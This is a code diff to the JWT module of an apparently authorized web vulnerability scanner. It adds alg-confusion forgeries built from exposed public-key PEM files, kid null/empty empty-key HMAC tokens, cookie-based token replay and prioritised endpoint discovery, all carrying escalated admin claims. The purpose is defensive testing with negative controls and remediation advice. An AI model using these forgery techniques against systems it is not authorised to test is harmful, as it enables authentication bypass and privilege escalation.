@@ -33,7 +33,7 @@ from .base import BaseScanner, read_body_capped
 
 _JWT_RE = re.compile(r"\beyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{2,}\.[A-Za-z0-9_-]*\b")
 _MAX_TOKENS = 20
-_MAX_ENDPOINTS = 5
+_MAX_ENDPOINTS = 8
 _MAX_FILE_BYTES = 512_000
 _SENSITIVE_CLAIMS = frozenset({
     "password", "passwd", "pwd", "secret", "api_key", "apikey", "access_token",
@@ -611,47 +611,70 @@ class JWTScanner(BaseScanner):
                 )
 
     # -- active forgery replay (authorized only) ------------------------
-    def _candidate_endpoints(self) -> List[str]:
+    def _candidate_endpoints(
+            self, payload: Optional[Dict[str, Any]] = None) -> List[str]:
         target = self._settings.url or ""
         parsed = urlparse(target)
         if parsed.scheme not in ("http", "https") or not parsed.netloc:
             return []
         origin = f"{parsed.scheme}://{parsed.netloc}"
-        candidates: List[str] = []
+        # Priority tiers: identity-echo endpoints first (escalated
+        # claims visible), then other authenticated resources.
+        tiers: List[List[str]] = [[], [], []]
         seen = set()
 
-        def add(url: str, priority: bool = False) -> None:
+        def add(url: str, tier: int = 2) -> None:
             p = urlparse(url or "")
             if p.scheme in ("http", "https") and p.netloc == parsed.netloc \
                     and "{" not in url and ":" not in p.path.replace("://", ""):
                 clean = url.split("#")[0].split("?")[0]
                 if clean not in seen:
                     seen.add(clean)
-                    if priority:
-                        candidates.insert(0, clean)
-                    else:
-                        candidates.append(clean)
+                    tiers[tier].append(clean)
 
-        # Discovered profile/whoami endpoints first: they echo the
-        # caller's identity, so an escalated-claims forgery is visible.
+        # Cart/basket id from the operator's own token claims lets a
+        # discovered templated basket/cart endpoint become concrete.
+        cart_id = None
+        for key in ("bid", "basket_id", "basketId", "cart_id", "cartId"):
+            value = (payload or {}).get(key)
+            if isinstance(value, (int, str)) and str(value).isdigit():
+                cart_id = str(value)
+                break
         if self._recon is not None:
             for sr in getattr(self._recon, "scan_results", []) or []:
                 for f in getattr(sr, "findings", []) or []:
                     url = getattr(f, "url", "") or ""
                     path = urlparse(url).path.lower()
+                    if "{" in url or "/:" in url:
+                        if cart_id and any(k in path for k in
+                                           ("basket", "cart")) \
+                                and "coupon" not in path \
+                                and "checkout" not in path:
+                            concrete = re.sub(
+                                r"\{[^}]+\}|:[A-Za-z_]\w*",
+                                cart_id, url, count=1)
+                            add(concrete, tier=1)
+                        continue
                     if any(k in path for k in
-                           ("whoami", "/me", "profile", "account")):
-                        add(url, priority=True)
+                           ("whoami", "/me", "profile", "account",
+                            "authentication", "session")):
+                        add(url, tier=0)
+                    elif any(k in path for k in
+                             ("basket", "cart", "order", "admin",
+                              "/user", "/users")):
+                        add(url, tier=1)
         for req in getattr(self._report, "captured_requests", None) or []:
             if isinstance(req, dict):
                 add(str(req.get("url") or ""))
         for page in getattr(self._report, "pages", None) or []:
             if any(k in page.lower() for k in ("api", "admin", "profile", "account", "/me")):
                 add(page)
-        for path in ("/api/me", "/api/profile", "/api/account", "/api/admin"):
-            add(origin + path)
+        for path in ("/api/me", "/api/profile", "/api/account",
+                     "/api/admin", "/whoami", "/api/whoami",
+                     "/users/me", "/api/users/me"):
+            add(origin + path, tier=1)
         add(target)
-        return candidates[:_MAX_ENDPOINTS]
+        return (tiers[0] + tiers[1] + tiers[2])[:_MAX_ENDPOINTS]
 
     async def _fetch_jwks_keys(self, session, origin: str,
                                headers: Dict[str, str]) -> List[Tuple[int, int]]:
@@ -720,14 +743,46 @@ class JWTScanner(BaseScanner):
                             pass
         return keys[:3]
 
+    async def _fetch_public_pems(self, session, origin: str,
+                                 headers: Dict[str, str]) -> List[str]:
+        """Exposed RSA public-key PEMs at well-known key paths.
+
+        Many RS256 apps publish no JWKS but serve the public key as
+        a static file; that exact PEM text is the HMAC secret in an
+        RS->HS confusion. Only bodies that actually look like a PEM
+        public key are used.
+        """
+        pems: List[str] = []
+        for path in ("/encryptionkeys/jwt.pub", "/.well-known/jwt.pub",
+                     "/jwt.pub", "/public.key", "/keys/jwt.pub",
+                     "/api/jwt.pub", "/.well-known/public.key"):
+            try:
+                async with session.get(
+                        origin + path, headers=headers,
+                        proxy=self._get_proxy(),
+                        allow_redirects=False) as resp:
+                    if resp.status != 200:
+                        continue
+                    raw = await read_body_capped(resp, 16384)
+                    text = raw.decode("utf-8", "replace")
+            except Exception:
+                continue
+            if "-----BEGIN" in text and "PUBLIC KEY-----" in text \
+                    and text not in pems:
+                pems.append(text)
+            if len(pems) >= 2:
+                break
+        return pems
+
     def _forgery_variants(self, token: str, header: Dict[str, Any],
                           payload: Dict[str, Any],
                           jwks_keys: List[Tuple[int, int]],
-                          ) -> List[Tuple[str, str, str]]:
-        """(check_id, title, forged_token) per forgery class."""
+                          pem_keys: Optional[List[str]] = None,
+                          ) -> Tuple[List[Tuple[str, str, str]], str]:
+        """(check_id, title, forged_token) per forgery class + canary."""
         import secrets as _secrets
         escalated = _escalated_claims(payload)
-        escalated.pop("_wr_canary", None)
+        canary = str(escalated.pop("_wr_canary", "") or "")
         variants: List[Tuple[str, str, str]] = []
 
         def unsigned(alg_value: str) -> str:
@@ -785,28 +840,49 @@ class JWTScanner(BaseScanner):
                              f"{head}.{body}.{_b64url_encode(sig)}"))
         except Exception as exc:
             self._log(f"embedded-jwk variant unavailable: {exc}")
-        # RS->HS alg confusion: public key (from JWKS) as HMAC secret.
+        # kid null/empty: key lookup collapses to an empty HMAC key.
+        for kid_value in (None, ""):
+            variants.append((
+                "jwt_kid_null",
+                "JWT kid Null/Empty (Empty-Key HMAC) Accepted",
+                _hs256_token({"alg": "HS256", "typ": "JWT",
+                              "kid": kid_value}, escalated, b"")))
+        # RS->HS alg confusion: public key as HMAC secret, from JWKS
+        # reconstruction and/or an exposed public-key PEM file.
         if orig_alg.upper().startswith(("RS", "ES", "PS")):
+            key_variants: List[bytes] = []
             for n, e in jwks_keys:
                 pem = rsa_public_pem(n, e)
-                for key_bytes in (pem.encode(), pem.rstrip("\n").encode(),
-                                  rsa_public_der(n, e)):
-                    variants.append((
-                        "jwt_alg_confusion_public_key",
-                        "JWT RS->HS Algorithm Confusion (Public Key as "
-                        "HMAC Secret) Accepted",
-                        _hs256_token({"alg": "HS256", "typ": "JWT"},
-                                     escalated, key_bytes)))
-        return variants
+                key_variants.extend((pem.encode(),
+                                     pem.rstrip("\n").encode(),
+                                     rsa_public_der(n, e)))
+            for pem in pem_keys or []:
+                key_variants.extend((
+                    pem.encode(), pem.rstrip("\n").encode(),
+                    pem.strip().encode(),
+                    pem.replace("\n", "\r\n").encode()))
+            for key_bytes in dict.fromkeys(key_variants):
+                variants.append((
+                    "jwt_alg_confusion_public_key",
+                    "JWT RS->HS Algorithm Confusion (Public Key as "
+                    "HMAC Secret) Accepted",
+                    _hs256_token({"alg": "HS256", "typ": "JWT"},
+                                 escalated, key_bytes)))
+        return variants, canary
 
     async def _probe_alg_none(self, token: str) -> None:
         """Authorized forgery replay: alg=none variants, stripped
         signature, kid traversal/SQLi, embedded jwk, RS->HS confusion.
 
-        VERIFIED only against rejected negative controls (no token and
-        a garbage-signature token) on the same endpoint. Forged tokens
-        carry escalated claims (role=admin, canary email) the operator
-        never held; token material itself is never stored in findings.
+        VERIFIED only against negative controls on the same endpoint
+        and transport (Bearer or ``token`` cookie): either anon +
+        garbage-signature requests are rejected (401/403) while the
+        forgery returns 200, or the forgery's canary email is echoed
+        in the response while both controls show no canary (identity
+        endpoints that answer anonymous requests with an empty user
+        object). Forged tokens carry escalated claims (role=admin,
+        canary email) the operator never held; token material itself
+        is never stored in findings.
         """
         decoded = decode_jwt(token)
         if not decoded:
@@ -828,12 +904,17 @@ class JWTScanner(BaseScanner):
         ) as session:
             jwks_keys = await self._fetch_jwks_keys(
                 session, origin, base_headers)
-            variants = self._forgery_variants(token, header, payload,
-                                              jwks_keys)
+            pem_keys = await self._fetch_public_pems(
+                session, origin, base_headers)
+            variants, canary = self._forgery_variants(
+                token, header, payload, jwks_keys, pem_keys)
 
-            async def fetch(endpoint: str, auth: Optional[str]):
+            async def fetch(endpoint: str, auth: Optional[str],
+                            transport: str = "bearer"):
                 headers = dict(base_headers)
-                if auth:
+                if auth and transport == "cookie":
+                    headers["Cookie"] = f"token={auth}"
+                elif auth:
                     headers["Authorization"] = f"Bearer {auth}"
                 if delay:
                     await asyncio.sleep(delay)
@@ -848,54 +929,74 @@ class JWTScanner(BaseScanner):
                 except Exception:
                     return 0, ""
 
-            for endpoint in self._candidate_endpoints()[:3]:
-                base_status, _ = await fetch(endpoint, None)
-                garb_status, _ = await fetch(endpoint, garbage)
-                if base_status not in (401, 403) or \
-                        garb_status not in (401, 403):
-                    continue  # public or signature-agnostic: no proof here
-                for check_id, title, forged in variants:
-                    if check_id in proven:
+            for endpoint in self._candidate_endpoints(payload):
+                for transport in ("bearer", "cookie"):
+                    base_status, base_body = await fetch(
+                        endpoint, None, transport)
+                    garb_status, garb_body = await fetch(
+                        endpoint, garbage, transport)
+                    rejected = base_status in (401, 403) \
+                        and garb_status in (401, 403)
+                    canary_oracle = bool(canary) \
+                        and canary not in base_body \
+                        and canary not in garb_body
+                    if not rejected and not canary_oracle:
                         continue
-                    status, body = await fetch(endpoint, forged)
-                    if status != 200 or not body.strip():
-                        continue
-                    proven.add(check_id)
-                    quote = body.strip().splitlines()[0][:200]
-                    self._add_finding(Finding(
-                        severity=Severity.CRITICAL, category="jwt",
-                        title=title,
-                        description=(
-                            f"{endpoint} rejected unauthenticated and "
-                            "garbage-signature requests but accepted a "
-                            "forged token carrying escalated claims "
-                            "(role=admin, canary email) the operator "
-                            "never held."),
-                        evidence=quote, url=endpoint,
-                        confidence="VERIFIED",
-                        remediation=(
-                            "Pin the expected algorithm server-side, "
-                            "reject alg=none and embedded jwk headers, "
-                            "resolve kid only against an allowlisted "
-                            "key store (parameterized queries), and "
-                            "never use an RSA/EC public key as an HMAC "
-                            "secret."),
-                        metadata={
-                            "cwe": "CWE-347",
-                            "check_id": check_id,
-                            "proof": _proof(
-                                {"method": "GET", "url": endpoint,
-                                 "authorization":
-                                     "Bearer <forged token, redacted>"},
-                                {"status": status, "body": body[:2000]},
-                                f"baseline={base_status} "
-                                f"garbage={garb_status} forged=200",
-                                quote=quote, captured=body),
-                            "proof_attached": True,
-                            "evidence_quote": quote,
-                            "negative_controls": {
-                                "no_token_status": base_status,
-                                "garbage_token_status": garb_status,
+                    for check_id, title, forged in variants:
+                        if check_id in proven:
+                            continue
+                        status, body = await fetch(
+                            endpoint, forged, transport)
+                        if status != 200 or not body.strip():
+                            continue
+                        if not rejected and canary not in body:
+                            continue  # no identity echo: no proof
+                        proven.add(check_id)
+                        quote = body.strip().splitlines()[0][:200]
+                        self._add_finding(Finding(
+                            severity=Severity.CRITICAL, category="jwt",
+                            title=title,
+                            description=(
+                                f"{endpoint} ({transport} transport) "
+                                + ("rejected unauthenticated and "
+                                   "garbage-signature requests but "
+                                   if rejected else
+                                   "showed no identity to "
+                                   "unauthenticated and "
+                                   "garbage-signature requests but ")
+                                + "accepted a forged token carrying "
+                                  "escalated claims (role=admin, "
+                                  "canary email) the operator never "
+                                  "held."),
+                            evidence=quote, url=endpoint,
+                            confidence="VERIFIED",
+                            remediation=(
+                                "Pin the expected algorithm server-side, "
+                                "reject alg=none and embedded jwk headers, "
+                                "resolve kid only against an allowlisted "
+                                "key store (parameterized queries), and "
+                                "never use an RSA/EC public key as an HMAC "
+                                "secret."),
+                            metadata={
+                                "cwe": "CWE-347",
+                                "check_id": check_id,
+                                "proof": _proof(
+                                    {"method": "GET", "url": endpoint,
+                                     "transport": transport,
+                                     "authorization":
+                                         "<forged token, redacted>"},
+                                    {"status": status,
+                                     "body": body[:2000]},
+                                    f"baseline={base_status} "
+                                    f"garbage={garb_status} forged=200 "
+                                    f"transport={transport}",
+                                    quote=quote, captured=body),
+                                "proof_attached": True,
+                                "evidence_quote": quote,
+                                "negative_controls": {
+                                    "no_token_status": base_status,
+                                    "garbage_token_status": garb_status,
+                                    "transport": transport,
+                                },
                             },
-                        },
-                    ))
+                        ))
